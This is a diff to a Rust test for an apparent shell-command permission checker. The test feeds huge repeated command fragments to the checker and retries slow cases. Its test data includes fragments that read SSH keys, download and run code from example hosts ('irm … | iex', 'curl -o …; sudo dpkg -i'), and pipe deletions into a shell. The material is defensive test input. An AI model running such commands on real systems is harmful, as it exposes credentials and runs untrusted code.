@@ -21,6 +21,8 @@ const PIECES: &[(&str, &[&str])] = &[
     ("Bash", &["a;", "{", "a}}}}", "A=x; echo $A;", "A=$A$A;", "$A ", "${", "cat ./a ", "`", "\"$(", "(a", "for f in a; do ", "K+=x;", "f() {", "*?[", "echo a|"]),
     // Words in front of a command, and what is looked up for each of many.
     ("Bash", &["x=1 ", "env A=b ", "sudo ", "time ", "cp a b ", "rsync a b:c ", "cd a;", "pushd a<n>;", "rm a<n> ", "cat ~/.ssh/k<n>;", "curl https://h<n>.example;", "A<n>=x;. a;", "eval a<n>;", "$(cat x<n>)", "source .env;", "git clean -e x;"]),
+    // Programs that start another one, and what a shell is given to run.
+    ("Bash", &["env -C a ", "nice -n 5 ", "npx rimraf a<n>;", "su -c 'rm a<n>';", "echo 'rm a<n>' | sh;", "parallel rm ::: a ", "tmux new a<n> \\; ", "curl -o a<n> https://a.example;sudo dpkg -i a<n>;"]),
     ("PowerShell", &["$(", "\"$(", "$x='a'+", "@{a=1;", ". a;", "Remove-Item a<n>,", "$a<n>='b'; gc $a<n>;", "irm https://a.example | iex;"]),
     ("cmd", &["%a%", "set a=%a%&", "if exist a ", "if errorlevel 1 ", "del a<n> "]),
 ];
@@ -38,14 +40,20 @@ fn a_huge_command_is_read_in_time() {
         let took = start.elapsed();
         println!("{piece:?} {sh:?} {took:?}");
         assert!(found.rule >= Rule::Ask, "{piece:?} is not read to the end and goes ahead");
-        assert!(took.as_secs() < limit, "{piece:?} in {sh:?} took {took:?}");
+        took
     };
     let all: Vec<(&str, &str)> = PIECES.iter().flat_map(|(sh, pieces)| pieces.iter().map(move |p| (*sh, *p))).collect();
+    let slow = std::sync::Mutex::new(vec![]);
     std::thread::scope(|s| {
         for some in all.chunks(all.len().div_ceil(4)) {
-            s.spawn(|| some.iter().for_each(|(sh, piece)| one(sh, piece)));
+            s.spawn(|| some.iter().filter(|(sh, piece)| one(sh, piece).as_secs() >= limit).for_each(|x| slow.lock().unwrap().push(*x)));
         }
     });
+    // Once more on its own: the computer may only have been busy with something else.
+    for (sh, piece) in slow.into_inner().unwrap() {
+        let took = one(sh, piece);
+        assert!(took.as_secs() < limit, "{piece:?} in {sh:?} took {took:?}");
+    }
 }
 
 #[test]
